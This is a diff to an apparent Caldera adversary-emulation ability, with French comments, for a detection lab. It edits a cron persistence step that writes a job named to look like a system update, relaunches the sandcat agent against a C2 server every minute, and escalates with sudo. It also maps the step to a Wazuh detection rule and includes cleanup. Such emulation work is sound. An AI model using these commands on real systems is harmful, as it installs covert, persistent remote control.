@@ -4,6 +4,9 @@
 # l'attaquant conserve ainsi son accès même si le processus est tué.
 # Détecté par la surveillance d'intégrité (FIM) des répertoires cron -> règle
 # Wazuh 100050 (T1053.003).
+# L'écriture dans /etc/cron.d exige les droits root : si l'agent n'est pas root
+# (cas du pivot en labuser), la commande passe par sudo (élévation T1548.003
+# obtenue à l'étape précédente).
 # NB : commande sur UNE seule ligne (Caldera supprime les sauts de ligne).
 - id: c3d9e2a1-7b4f-4e8c-9a16-5f2d8b3c6e07
   name: Persistance via cron
@@ -16,6 +19,6 @@
     linux:
       sh:
         command: |-
-          echo '* * * * * root pgrep -f /tmp/sandcat >/dev/null 2>&1 || /tmp/sandcat -server http://203.0.113.50:8888 -group red >/tmp/.sc.log 2>&1' > /etc/cron.d/system-update && chmod 644 /etc/cron.d/system-update && echo "persistance cron installee : /etc/cron.d/system-update"
+          SU=; [ "$(id -u)" -ne 0 ] && SU='sudo -n'; echo '* * * * * root pgrep -f /tmp/sandcat >/dev/null 2>&1 || /tmp/sandcat -server http://203.0.113.50:8888 -group red >/tmp/.sc.log 2>&1' | $SU tee /etc/cron.d/system-update >/dev/null && $SU chmod 644 /etc/cron.d/system-update && echo "persistance cron installee : /etc/cron.d/system-update"
         cleanup: |-
-          rm -f /etc/cron.d/system-update
+          SU=; [ "$(id -u)" -ne 0 ] && SU='sudo -n'; $SU rm -f /etc/cron.d/system-update
